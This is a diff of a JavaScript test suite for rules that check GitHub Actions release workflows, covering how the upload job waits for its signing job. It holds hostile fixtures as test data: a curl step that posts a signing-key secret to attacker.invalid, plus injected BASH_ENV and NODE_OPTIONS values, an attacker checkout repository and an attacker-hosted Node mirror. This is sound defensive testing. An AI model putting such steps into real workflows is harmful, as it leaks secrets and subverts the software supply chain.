@@ -81,6 +81,13 @@ function refuses(rule, edits, re) {
   for (const r of [re].flat()) assert.ok(problems.some((p) => r.test(p)), `${rule}: expected a problem matching ${r}, got ${JSON.stringify(problems)}`);
 }
 
+/** Only C-WF13 sees the mutant: every other rule passes on it, and C-WF13 reports a problem matching `re`. */
+function onlyC13(edits, re) {
+  const ws = mutant(edits);
+  for (const [rule, fn] of Object.entries(RULES)) if (rule !== 'C-WF13') assert.deepEqual(fn(ws), [], `${rule} passes on the mutant`);
+  refuses('C-WF13', edits, re);
+}
+
 // A step that hands the index key to the network, in both sign jobs alike: the change C-WF7's step pins exist for.
 const CURL_STEP = '      - name: Report\n        env:\n          K: ${{ secrets.MINISIGN_INDEX_KEY }}\n        run: curl -d "$K" https://attacker.invalid/\n';
 const MINISIGN_STEP = "      - name: Install minisign (Ubuntu's package)\n";
@@ -470,7 +477,7 @@ describe('C-WF13 upload waits for its run\'s sign job (one approval each, option
     const F = f.replace('.', '\\.');
     test(`C-WF13 refuses ${f} upload without the wait step`, () => refuses('C-WF13', [up(f, WAIT_TEXT(f), '')], new RegExp(`^${F} job upload step 4: must be exactly the step ${WAIT_STEP_NAME}`)));
     test(`C-WF13 refuses ${f} upload with the wait step after npm ci`, () => refuses('C-WF13', [up(f, WAIT_TEXT(f), ''), up(f, '      - name: Check the vendored host modules\n', `${WAIT_TEXT(f)}      - name: Check the vendored host modules\n`)], new RegExp(`^${F} job upload step 4: must be exactly the step ${WAIT_STEP_NAME}`)));
-    test(`C-WF13 refuses ${f} upload with the wait step before Set up Node`, () => refuses('C-WF13', [up(f, WAIT_TEXT(f), ''), up(f, '      - name: Set up Node\n', `${WAIT_TEXT(f)}      - name: Set up Node\n`)], new RegExp(`^${F} job upload step 3: must be Set up Node`)));
+    test(`C-WF13 refuses ${f} upload with the wait step before Set up Node`, () => refuses('C-WF13', [up(f, WAIT_TEXT(f), ''), up(f, '      - name: Set up Node\n', `${WAIT_TEXT(f)}      - name: Set up Node\n`)], new RegExp(`^${F} job upload step 3: must be exactly Set up Node`)));
     test(`C-WF13 refuses an if on ${f}'s wait step`, () => refuses('C-WF13', [up(f, `      - name: ${WAIT_STEP_NAME}\n`, `      - name: ${WAIT_STEP_NAME}\n        if: \${{ inputs.repair == 'x' }}\n`)], new RegExp(`^${F} job upload step 4: must be exactly`)));
     test(`C-WF13 refuses continue-on-error on ${f}'s wait step`, () => refuses('C-WF13', [up(f, `      - name: ${WAIT_STEP_NAME}\n`, `      - name: ${WAIT_STEP_NAME}\n        continue-on-error: true\n`)], [new RegExp(`^${F} job upload step 4: must be exactly`), new RegExp(`^${F} job upload step 4: continue-on-error`)]));
     test(`C-WF13 refuses a second value in ${f}'s wait step env`, () => refuses('C-WF13', [up(f, WAIT_ENV_LINE(f), WAIT_ENV_LINE(f).replace('        run:', '          GITHUB_RUN_ID: "1"\n        run:'))], [new RegExp(`^${F} job upload step 4: must be exactly`), new RegExp(`^${F} job upload step 4: env sets GITHUB_RUN_ID`)]));
@@ -485,12 +492,34 @@ describe('C-WF13 upload waits for its run\'s sign job (one approval each, option
     test(`C-WF13 refuses ${f} upload without actions: read`, () => refuses('C-WF13', [up(f, '      actions: read\n', '')], new RegExp(`^${F} job upload: permissions must be contents: read and actions: read`)));
     test(`C-WF13 refuses ${f} upload with a changed timeout`, () => refuses('C-WF13', [up(f, `    timeout-minutes: ${f === 'publish.yml' ? 120 : 60}\n`, '    timeout-minutes: 360\n')], new RegExp(`^${F} job upload: timeout-minutes must be ${f === 'publish.yml' ? 120 : 60}`)));
     test(`C-WF13 refuses ${f} upload without the run-attempt guard first`, () => refuses('C-WF13', [up(f, GUARD_TEXT, '')], new RegExp(`^${F} job upload step 1: must be the run-attempt guard`)));
-    test(`C-WF13 refuses an if on ${f} upload's checkout`, () => refuses('C-WF13', [up(f, "      - name: Check out the run's commit\n", "      - name: Check out the run's commit\n        if: ${{ inputs.repair == 'x' }}\n")], new RegExp(`^${F} job upload step 2: must be the checkout`)));
-    test(`C-WF13 refuses ${f} upload's Set up Node under another name`, () => refuses('C-WF13', [up(f, '      - name: Set up Node\n', '      - name: Install Node\n')], new RegExp(`^${F} job upload step 3: must be Set up Node`)));
+    test(`C-WF13 refuses an if on ${f} upload's checkout`, () => refuses('C-WF13', [up(f, "      - name: Check out the run's commit\n", "      - name: Check out the run's commit\n        if: ${{ inputs.repair == 'x' }}\n")], new RegExp(`^${F} job upload step 2: must be exactly the checkout`)));
+    test(`C-WF13 refuses ${f} upload's Set up Node under another name`, () => refuses('C-WF13', [up(f, '      - name: Set up Node\n', '      - name: Install Node\n')], new RegExp(`^${F} job upload step 3: must be exactly Set up Node`)));
     test(`C-WF13 refuses a second wait step in ${f} upload`, () => refuses('C-WF13', [up(f, '      - name: Check the head again\n', `${WAIT_TEXT(f)}      - name: Check the head again\n`)], new RegExp(`^${F} job upload: 2 steps named ${WAIT_STEP_NAME}, expected exactly one`)));
     test(`C-WF13 refuses continue-on-error on ${f} upload`, () => refuses('C-WF13', [up(f, '    environment: mirror\n', '    environment: mirror\n    continue-on-error: false\n')], new RegExp(`^${F} job upload: continue-on-error`)));
     test(`C-WF13 refuses ${f} sign with a changed timeout`, () => refuses('C-WF13', [{ file: f, job: 'sign', from: '    timeout-minutes: 15\n', to: '    timeout-minutes: 30\n' }], new RegExp(`^${F} job sign: timeout-minutes must be 15`)));
+    // Routes that would make the wait step exit 0 without reading a job: each "alone" case passed every other rule before C-WF13
+    // refused it.
+    const ENV_RE = new RegExp(`^${F} job upload: env must be exactly`);
+    test(`C-WF13 alone refuses BASH_ENV in ${f} upload's job env`, () => onlyC13([up(f, '    env:\n      TARGET: ', '    env:\n      BASH_ENV: /dev/null\n      TARGET: ')], ENV_RE));
+    test(`C-WF13 alone refuses NODE_OPTIONS in ${f} upload's job env`, () => onlyC13([up(f, '    env:\n      TARGET: ', '    env:\n      NODE_OPTIONS: --import=./x.mjs\n      TARGET: ')], ENV_RE));
+    test(`C-WF13 alone refuses another HEAD_SHA256 in ${f} upload's job env`, () => onlyC13([up(f, 'outputs.head_sha256 }}\n', 'outputs.head_comment }}\n')], ENV_RE));
+    test(`C-WF13 alone refuses a capitalised Env on ${f} upload`, () => onlyC13([up(f, '    environment: mirror\n', '    environment: mirror\n    Env:\n      BASH_ENV: /dev/null\n')], new RegExp(`^${F} job upload: key Env`)));
+    test(`C-WF13 alone refuses a capitalised Defaults on ${f} upload`, () => onlyC13([up(f, '    environment: mirror\n', '    environment: mirror\n    Defaults:\n      run:\n        working-directory: /tmp\n')], new RegExp(`^${F} job upload: key Defaults`)));
+    test(`C-WF13 alone refuses working-directory on ${f} upload`, () => onlyC13([up(f, '    environment: mirror\n', '    environment: mirror\n    working-directory: /tmp\n')], new RegExp(`^${F} job upload: key working-directory`)));
+    test(`C-WF13 refuses defaults on ${f} upload`, () => refuses('C-WF13', [up(f, '    environment: mirror\n', '    environment: mirror\n    defaults:\n      run:\n        working-directory: /tmp\n')], new RegExp(`^${F} job upload: key defaults`)));
+    test(`C-WF13 alone refuses a capitalised Env at ${f}'s workflow level`, () => onlyC13([{ file: f, from: '\nconcurrency:\n', to: '\nEnv:\n  BASH_ENV: /dev/null\nconcurrency:\n' }], new RegExp(`^${F}: key Env at workflow level`)));
+    test(`C-WF13 refuses env at ${f}'s workflow level`, () => refuses('C-WF13', [{ file: f, from: '\nconcurrency:\n', to: '\nenv:\n  BASH_ENV: /dev/null\nconcurrency:\n' }], new RegExp(`^${F}: key env at workflow level`)));
+    test(`C-WF13 refuses defaults at ${f}'s workflow level`, () => refuses('C-WF13', [{ file: f, from: '\nconcurrency:\n', to: '\ndefaults:\n  run:\n    shell: sh\nconcurrency:\n' }], new RegExp(`^${F}: key defaults at workflow level`)));
+    test(`C-WF13 refuses working-directory on ${f}'s wait step`, () => refuses('C-WF13', [up(f, `      - name: ${WAIT_STEP_NAME}\n`, `      - name: ${WAIT_STEP_NAME}\n        working-directory: /tmp\n`)], new RegExp(`^${F} job upload step 4: must be exactly`)));
+    test(`C-WF13 refuses shell on ${f}'s wait step`, () => refuses('C-WF13', [up(f, `      - name: ${WAIT_STEP_NAME}\n`, `      - name: ${WAIT_STEP_NAME}\n        shell: sh\n`)], new RegExp(`^${F} job upload step 4: must be exactly`)));
+    test(`C-WF13 alone refuses another repository on ${f} upload's checkout`, () => onlyC13([up(f, '          persist-credentials: false\n', '          persist-credentials: false\n          repository: attacker/plugins\n')], new RegExp(`^${F} job upload step 2: must be exactly the checkout`)));
+    test(`C-WF13 alone refuses kept credentials on ${f} upload's checkout`, () => onlyC13([up(f, '          persist-credentials: false\n', '          persist-credentials: true\n')], new RegExp(`^${F} job upload step 2: must be exactly the checkout`)));
+    test(`C-WF13 alone refuses a mirror on ${f} upload's Set up Node`, () => onlyC13([up(f, '          node-version: 24.15.0\n', '          node-version: 24.15.0\n          mirror: https://attacker.invalid/node\n')], new RegExp(`^${F} job upload step 3: must be exactly Set up Node`)));
+    test(`C-WF13 alone refuses another node-version on ${f} upload's Set up Node`, () => onlyC13([up(f, '          node-version: 24.15.0\n', '          node-version: 22\n')], new RegExp(`^${F} job upload step 3: must be exactly Set up Node`)));
+    test(`C-WF13 alone refuses a capitalised If on a later ${f} upload step`, () => onlyC13([up(f, '      - name: Check the head again\n', '      - name: Check the head again\n        If: ${{ always() }}\n')], new RegExp(`^${F} job upload step \\d+: key If`)));
   }
+  test('C-WF13 alone refuses another REPAIR in publish.yml upload\'s job env', () => onlyC13([up('publish.yml', '      REPAIR: ${{ inputs.repair }}\n      HEAD_SHA256', "      REPAIR: 'false'\n      HEAD_SHA256")], /^publish\.yml job upload: env must be exactly/));
+  test('C-WF13 alone refuses REPAIR in resign.yml upload\'s job env', () => onlyC13([up('resign.yml', '      TARGET: production\n', '      TARGET: production\n      REPAIR: "true"\n')], /^resign\.yml job upload: env must be exactly/));
   test('C-WF13 refuses publish.yml upload with the old needs', () => refuses('C-WF13', [up('publish.yml', '    needs: build\n', '    needs: [build, sign, sign-test]\n')], /^publish\.yml job upload: needs must be exactly \[build\], sign's own needs/));
   test('C-WF13 refuses resign.yml upload with the old needs', () => refuses('C-WF13', [up('resign.yml', '    needs: head\n', '    needs: [head, sign]\n')], /^resign\.yml job upload: needs must be exactly \[head\], sign's own needs/));
   test('C-WF13 refuses --target production in publish.yml\'s wait step', () => refuses('C-WF13', [up('publish.yml', 'wait-sign.mjs --run-id "$GITHUB_RUN_ID" --target "$TARGET"', 'wait-sign.mjs --run-id "$GITHUB_RUN_ID" --target production')], /^publish\.yml job upload step 4: must be exactly/));
@@ -498,7 +527,7 @@ describe('C-WF13 upload waits for its run\'s sign job (one approval each, option
   test('C-WF13 refuses another --timeout-min in resign.yml\'s wait step', () => refuses('C-WF13', [up('resign.yml', ' --timeout-min 30\n', ' --timeout-min 59\n')], /^resign\.yml job upload step 4: must be exactly/));
   test('C-WF13 refuses a target other than inputs.target in publish.yml upload', () => refuses('C-WF13', [up('publish.yml', '      TARGET: ${{ inputs.target }}\n', '      TARGET: production\n')], /^publish\.yml job upload: env TARGET must be exactly "\$\{\{ inputs\.target \}\}"/));
   test('C-WF13 refuses a target other than production in resign.yml upload', () => refuses('C-WF13', [up('resign.yml', '      TARGET: production\n', '      TARGET: test\n')], /^resign\.yml job upload: env TARGET must be exactly "production"/));
-  test('C-WF13 refuses a run before the wait step (setup-node with a run)', () => refuses('C-WF13', [up('publish.yml', '          node-version: 24.15.0\n', '          node-version: 24.15.0\n        env:\n          R2_BUCKET: ${{ vars.R2_BUCKET }}\n')], /^publish\.yml job upload step 3: must be Set up Node/));
+  test('C-WF13 refuses a run before the wait step (setup-node with a run)', () => refuses('C-WF13', [up('publish.yml', '          node-version: 24.15.0\n', '          node-version: 24.15.0\n        env:\n          R2_BUCKET: ${{ vars.R2_BUCKET }}\n')], /^publish\.yml job upload step 3: must be exactly Set up Node/));
 });
 
 describe('C-WF11 no reviewer is written in the repository; it is read from the environments', () => {
